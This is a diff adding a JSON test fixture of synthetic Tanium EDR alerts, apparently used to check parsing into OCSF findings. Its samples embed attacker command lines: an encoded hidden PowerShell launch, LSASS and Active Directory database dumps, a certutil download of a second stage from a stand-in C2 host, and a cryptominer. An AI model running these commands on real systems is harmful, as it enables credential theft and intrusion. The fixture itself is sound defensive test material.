@@ -1,0 +1,22 @@
+{
+  "id": "tanium_threat_response_json",
+  "category": "edr_xdr_ndr_endpoint",
+  "vendor": "Tanium Threat Response",
+  "description": "Enterprise edr xdr ndr endpoint telemetry (JSON) for Tanium Threat Response [wave2]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "finding_info.title"
+  ],
+  "samples": [
+    "{\"alert_id\":\"tan-1001\",\"created_at\":\"2026-11-28T14:22:01.120Z\",\"computer_name\":\"wkstn-alice.corp.example.com\",\"computer_ip\":\"10.20.1.15\",\"intel_name\":\"Encoded PowerShell Spawned by Office\",\"intel_type\":\"signals\",\"severity\":\"high\",\"priority\":\"high\",\"match_type\":\"process\",\"details\":{\"match\":{\"properties\":{\"process\":\"powershell.exe\",\"command_line\":\"powershell.exe -NoP -W Hidden -Enc SQBFAFgA\",\"parent_process\":\"WINWORD.EXE\",\"user\":\"CORP\\\\alice\",\"sha256\":\"1111111111111111111111111111111111111111111111111111111111110001\",\"file_path\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\"}}}}",
+    "{\"alert_id\":\"tan-1002\",\"created_at\":\"2026-11-28T14:22:06.230Z\",\"computer_name\":\"wkstn-charlie.corp.example.com\",\"computer_ip\":\"10.20.1.18\",\"intel_name\":\"Comsvcs MiniDump LSASS Credential Access\",\"intel_type\":\"signals\",\"severity\":\"critical\",\"priority\":\"critical\",\"match_type\":\"process\",\"details\":{\"match\":{\"properties\":{\"process\":\"rundll32.exe\",\"command_line\":\"rundll32.exe comsvcs.dll, MiniDump 612 C:\\\\Temp\\\\lsass.dmp full\",\"parent_process\":\"powershell.exe\",\"user\":\"CORP\\\\charlie\",\"sha256\":\"6666666666666666666666666666666666666666666666666666666666660006\",\"file_path\":\"C:\\\\Windows\\\\System32\\\\rundll32.exe\"}}}}",
+    "{\"alert_id\":\"tan-1003\",\"created_at\":\"2026-11-28T14:22:11.340Z\",\"computer_name\":\"wkstn-bob.corp.example.com\",\"computer_ip\":\"10.20.1.16\",\"intel_name\":\"Certutil Ingress Tool Transfer\",\"intel_type\":\"signals\",\"severity\":\"medium\",\"priority\":\"medium\",\"match_type\":\"process\",\"details\":{\"match\":{\"properties\":{\"process\":\"certutil.exe\",\"command_line\":\"certutil.exe -urlcache -f https://c2.example.net/stage2.bin C:\\\\Temp\\\\s2.bin\",\"parent_process\":\"cmd.exe\",\"user\":\"CORP\\\\bob\",\"sha256\":\"4444444444444444444444444444444444444444444444444444444444440004\",\"file_path\":\"C:\\\\Windows\\\\System32\\\\certutil.exe\"}}}}",
+    "{\"alert_id\":\"tan-1004\",\"created_at\":\"2026-11-28T14:22:16.450Z\",\"computer_name\":\"wkstn-eve.corp.example.com\",\"computer_ip\":\"10.20.8.41\",\"intel_name\":\"Known C2 IP Outbound Connection\",\"intel_type\":\"openioc\",\"severity\":\"high\",\"priority\":\"high\",\"match_type\":\"network\",\"details\":{\"match\":{\"properties\":{\"process\":\"beacon.exe\",\"command_line\":\"C:\\\\Users\\\\Public\\\\beacon.exe\",\"parent_process\":\"explorer.exe\",\"user\":\"CORP\\\\eve\",\"remote_ip\":\"203.0.113.199\",\"remote_port\":443}}}}",
+    "{\"alert_id\":\"tan-1005\",\"created_at\":\"2026-11-28T14:22:21.560Z\",\"computer_name\":\"srv-dc-01.corp.example.com\",\"computer_ip\":\"10.20.0.10\",\"intel_name\":\"NTDSutil IFM Active Directory Dump\",\"intel_type\":\"signals\",\"severity\":\"critical\",\"priority\":\"critical\",\"match_type\":\"process\",\"details\":{\"match\":{\"properties\":{\"process\":\"ntdsutil.exe\",\"command_line\":\"ntdsutil \\\"ac i ntds\\\" \\\"ifm\\\" \\\"create full C:\\\\Temp\\\\ntds\\\" q q\",\"parent_process\":\"cmd.exe\",\"user\":\"CORP\\\\svc_ad_admin\",\"sha256\":\"3333333333333333333333333333333333333333333333333333333333330003\",\"file_path\":\"C:\\\\Windows\\\\System32\\\\ntdsutil.exe\"}}}}",
+    "{\"alert_id\":\"tan-1006\",\"created_at\":\"2026-11-28T14:22:26.670Z\",\"computer_name\":\"srv-app-02.corp.example.com\",\"computer_ip\":\"10.20.3.12\",\"intel_name\":\"YARA Match - XMRig Cryptominer\",\"intel_type\":\"yara\",\"severity\":\"high\",\"priority\":\"high\",\"match_type\":\"file\",\"details\":{\"match\":{\"properties\":{\"process\":\"xmrig\",\"command_line\":\"/tmp/.cache/xmrig\",\"parent_process\":\"bash\",\"user\":\"root\",\"sha256\":\"3333cccc3333cccc3333cccc3333cccc3333cccc3333cccc3333cccc33330003\",\"file_path\":\"/tmp/.cache/xmrig\"}}}}"
+  ]
+}
